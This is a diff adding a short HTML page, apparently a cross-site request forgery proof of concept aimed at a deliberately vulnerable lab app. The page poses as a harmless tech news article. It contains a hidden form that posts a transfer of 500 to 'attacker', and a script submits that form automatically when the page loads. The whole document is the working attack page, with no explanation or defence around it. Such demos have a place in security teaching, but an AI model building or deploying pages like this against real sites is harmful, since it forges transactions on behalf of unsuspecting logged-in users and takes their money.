@@ -1,0 +1,19 @@
+<!-- attacker.html (open in browser or host elsewhere) -->
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Cool News</title></head>
+<body>
+  <h1>Cool Tech Article</h1>
+  <p>Enjoy this news…</p>
+
+  <!-- Hidden form posts to the victim app -->
+  <form action="http://169.254.21.241:8081/CSRF/no_CSRF/login/transfer.php" method="POST" style="display:none;">
+    <input type="hidden" name="to" value="attacker" />
+    <input type="hidden" name="amount" value="500" />
+  </form>
+  <script>
+    // auto-submit when page loads
+    document.forms[0].submit();
+  </script>
+</body>
+</html>
